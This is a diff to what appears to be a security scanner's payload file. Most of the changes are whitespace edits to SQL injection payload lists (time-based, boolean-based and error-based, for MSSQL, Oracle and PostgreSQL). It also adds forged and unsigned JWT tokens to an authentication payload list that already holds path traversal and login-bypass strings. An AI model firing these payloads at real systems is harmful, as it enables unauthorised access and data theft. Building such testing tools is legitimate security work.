@@ -84,20 +84,20 @@ class SQLiPayloads:
         "'; WAITFOR DELAY '0:0:5'-- ",            
         "1; WAITFOR DELAY '0:0:5'-- ",           
         #Oracle 
-        "1' AND 1=DBMS_PIPE.RECEIVE_MESSAGE(('a'),5)-- ",
+        "1' AND 1=DBMS_PIPE.RECEIVE_MESSAGE(('a'),5)-- ",        
     ]
 
     BOOLEAN_BASED_PAIRS = [
-        ("1' AND '1'='1", "1' AND '1'='2"),
-        ("1' AND 1=1#",   "1' AND 1=2#"),
-        ("1' AND 1=1-- ", "1' AND 1=2-- "),
-        ("1' OR 1=1#",    "1' AND 1=0#"),
-        ("' AND (SELECT 1)=1-- ", "' AND (SELECT 1)=2-- "),
-        
-    ]
+         ("1' AND '1'='1", "1' AND '1'='2"),
+         ("1' AND 1=1#",   "1' AND 1=2#"),
+         ("1' AND 1=1-- ", "1' AND 1=2-- "),
+         ("1' OR 1=1#",    "1' AND 1=0#"),
+         ("' AND (SELECT 1)=1-- ", "' AND (SELECT 1)=2-- "),
+         
+     ]
 
     ERROR_BASED = [
-        #Kích hoạt lỗi cú pháp
+    #Kích hoạt lỗi cú pháp
         "'",
         '"',
         "1'",
@@ -108,7 +108,7 @@ class SQLiPayloads:
         #PostgreSQL
         "' AND 1=CAST(version() AS int)-- ",
         #Oracle Database 
-        "' AND 1=TO_NUMBER((SELECT banner FROM v$version WHERE ROWNUM=1))-- ",
+        "' AND 1=TO_NUMBER((SELECT banner FROM v$version WHERE ROWNUM=1))-- ",        
     ]
 
     POSTGRES_ORDER_BY = [
@@ -214,6 +214,10 @@ class AuthPayloads:
         "admin",
         "../../../etc/passwd",
         "' OR '1'='1",
+        "eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiJ9.",
+        "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiJ9.invalid-signature",
+        "eyJhbGciOiJIUzI1NiJ9.e30.invalid-signature",
+        "not.a.jwt",
     ]
 
     JWT_ATTACKS = [
